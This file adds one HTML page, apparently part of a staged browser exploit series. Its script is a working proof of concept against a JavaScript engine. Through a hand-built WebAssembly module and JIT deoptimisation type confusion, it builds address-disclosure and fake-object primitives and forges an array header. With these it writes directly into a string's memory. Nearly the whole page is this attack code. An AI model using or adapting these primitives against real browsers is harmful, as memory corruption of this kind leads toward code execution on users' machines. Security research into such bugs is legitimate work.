@@ -1,0 +1,184 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>T07.2.1 — Memory Write, fresh hand per attempt</title>
+<style>
+ body{margin:0;background:#0b0b0b;color:#0f0;font:15px monospace;padding:12px;white-space:pre-wrap}
+</style>
+<pre id="out">RUNNING</pre>
+<script>
+"use strict";
+// T07.2.1 - write only, and one completely fresh "hand" for every single
+// materialise attempt.
+//
+// Background: on the vehicle the FIRST fakeobj on a page succeeds and every
+// later one returns null. T07.2 removed the read probe so the write view is
+// the first fakeobj. This page goes one step further: a hand is a fresh
+// WebAssembly.Instance (its own globals, its own callback), a fresh pair of
+// prototype objects and a fresh accessor function. Nothing at all is shared
+// between two hands, so a hand that already produced one materialise can
+// never influence the next attempt.
+//
+//  1. disclose addresses with throw-away hands
+//  2. build a synthetic JSArray header over a crafted object
+//  3. materialise it with a brand-new hand
+//  4. write through it into a string's character data
+//  5. confirm by reading the string normally in JS
+//
+// Only memory belonging to a string this page created is modified.
+
+const out = document.getElementById("out");
+const log = (s) => { out.textContent += "\n" + s; };
+const KEEP = [];
+const W = 90000;           // warm-up calls per hand
+const ADDR_TRIES = 4;      // fresh hands allowed per address disclosure
+const MAX_ATTEMPTS = 12;   // fresh hands allowed for the write view
+
+const wb = new Uint8Array([0,97,115,109,1,0,0,0,1,12,3,96,0,0,96,0,1,111,96,0,1,126,2,16,1,3,101,110,118,8,99,97,108,108,98,97,99,107,0,0,3,3,2,1,2,6,11,2,111,1,208,111,11,126,1,66,0,11,7,27,4,5,103,95,114,101,102,3,0,5,103,95,105,54,52,3,1,2,114,114,0,1,2,114,108,0,2,10,15,2,6,0,16,0,35,0,11,6,0,16,0,35,1,11]);
+const wm = new WebAssembly.Module(wb);
+
+let salt = 0;
+let hands = 0;
+
+// ---- one hand: fresh wasm instance, fresh callback, fresh globals ----------
+function newHand() {
+  hands++;
+  const h = { armed: false, ap: null, ex: null };
+  const inst = new WebAssembly.Instance(wm, {
+    env: { callback: () => { if (h.armed) h.ap.deopt = 1; } }
+  });
+  h.ex = inst.exports;
+  KEEP.push(inst);
+  return h;
+}
+
+// ---- address disclosure: object -> BigInt raw tagged word ------------------
+function addrHand(t) {
+  const h = newHand();
+  const ex = h.ex;
+  function A() {} function B() {}
+  Object.defineProperty(A.prototype, "x", { get: ex.rl, configurable: true });
+  Object.defineProperty(B.prototype, "x", { get: ex.rr, configurable: true });
+  const f = eval("(function af_" + (salt++) + "(o){return o.x;})");
+  const i = new A(), r = new B();
+  KEEP.push(A, B, f, i, r);
+  ex.g_ref.value = t;
+  ex.g_i64.value = 43n;
+  h.armed = false; h.ap = B.prototype;
+  for (let k = 0; k < W; k++) { f(i); f(i); f(r); }
+  f(i);
+  h.armed = true;
+  const x = f(r);
+  return typeof x === "bigint" ? x : null;
+}
+
+function addrOf(t) {
+  for (let n = 0; n < ADDR_TRIES; n++) {
+    let a = null;
+    try { a = addrHand(t); } catch (e) { a = null; }
+    if (a) return a;
+  }
+  return null;
+}
+
+// ---- materialise: BigInt raw word -> object, on a brand-new hand -----------
+function viewHand(addr) {
+  const h = newHand();
+  const ex = h.ex;
+  function A() {} function B() {}
+  Object.defineProperty(A.prototype, "x", { get: ex.rr, configurable: true });
+  Object.defineProperty(B.prototype, "x", { get: ex.rl, configurable: true });
+  const f = eval("(function mf_" + (salt++) + "(o){return o.x;})");
+  const r = new A(), i = new B();
+  KEEP.push(A, B, f, r, i);
+  ex.g_ref.value = { ph: 1 };
+  ex.g_i64.value = addr;
+  h.armed = false; h.ap = B.prototype;
+  for (let k = 0; k < W; k++) { f(r); f(r); f(i); }
+  f(r);
+  h.armed = true;
+  const x = f(i);
+  if ((typeof x === "object" && x !== null) || typeof x === "function") return x;
+  return null;
+}
+
+function putPtr(holder, field, P) { holder[field] = Number((P - 1n) >> 1n); }
+
+try {
+  const o = {};
+  const R = { f0: o, f1: o, f2: o, f3: o, f4: o, f5: o, f6: o, f7: o, f8: o, f9: o };
+  const STR = "ABCDEFGH";
+  KEEP.push(o, R, STR);
+  const EXPECT = String.fromCharCode(65,66,67,68,69,70,71,72); // heap copy, distinct object
+
+  // Snapshot the text as numbers, not as another reference to the same string:
+  // the write below mutates the string object in place, so every reference to
+  // it - including one taken earlier - would read back the corrupted value.
+  const codesNow = () => {
+    const a = [];
+    for (let i = 0; i < STR.length; i++) a.push(STR.charCodeAt(i));
+    return a;
+  };
+  const textOf = (a) => String.fromCharCode.apply(null, a);
+  const beforeCodes = codesNow();
+  log("string before : \"" + textOf(beforeCodes) + "\"");
+
+  const Ra = addrOf(R), Sa = addrOf(STR);
+  if (!Ra || !Sa) {
+    log("NOT_REACHED: address disclosure unavailable (" + hands + " hands).");
+    throw 0;
+  }
+  const Rt = Ra & ~1n, St = Sa & ~1n;
+  log("addresses     : R=0x" + Rt.toString(16) + " string=0x" + St.toString(16));
+
+  // ---- write primitive: synthetic array over a crafted FixedArray ----
+  const val = 0x31B130;   // Smi encoding 0x636261 -> bytes 61 62 63 at the target
+
+  function differsFromCopy(after) {
+    if (typeof after !== "string") return false;
+    if (after.length !== EXPECT.length) return true;
+    for (let i = 0; i < EXPECT.length; i++) {
+      if (after.charCodeAt(i) !== EXPECT.charCodeAt(i)) return true;
+    }
+    return false;
+  }
+
+  const handsForAddr = hands;
+  let confirmed = false, attempts = 0, lastNote = "", trail = "";
+
+  for (let attempt = 1; attempt <= MAX_ATTEMPTS && !confirmed; attempt++) {
+    attempts = attempt;
+
+    // the synthetic header lives in R's in-object fields, so it starts at R+0xC
+    putPtr(R, "f0", 0x0007185Dn);   // map     : SMI array
+    putPtr(R, "f1", 0x000007BDn);   // props   : empty FixedArray
+    putPtr(R, "f2", ((St + 11n) & 0xffffffffn) | 1n); // elements: inside the string
+    putPtr(R, "f3", 0x09n);         // length  : Smi 4
+
+    let G = null;
+    try { G = viewHand((Rt + 0xcn) | 1n); } catch (e) { G = null; }
+    if (!G) { trail += "v"; lastNote = "view unavailable"; continue; }
+
+    try { G[0] = val; } catch (e) { trail += "w"; lastNote = "write rejected"; continue; }
+
+    let after;
+    try { after = String(STR); } catch (e) { trail += "r"; lastNote = "readback threw"; continue; }
+
+    if (differsFromCopy(after)) { confirmed = true; trail += "*"; }
+    else { trail += "0"; lastNote = "no effect"; }
+  }
+
+  let finalText;
+  try { finalText = String(STR); } catch (e) { finalText = "ERR:" + ((e && e.message) || e); }
+  log("hands used    : " + hands + " (" + handsForAddr + " for addresses, " +
+      (hands - handsForAddr) + " for the write view)");
+  log("attempts      : " + attempts + "   trail: " + trail);
+  if (lastNote && !confirmed) log("last failure  : " + lastNote);
+  log("string after  : \"" + finalText + "\"");
+  log("");
+  log(confirmed ? "RESULT: MEMORY WRITE CONFIRMED"
+                : "RESULT: write did not change the target");
+  if (confirmed) log("  the string's characters were modified through synthetic-object memory access");
+} catch (e) {
+  if (e !== 0) log("EXC: " + ((e && e.message) || e));
+}
+</script>
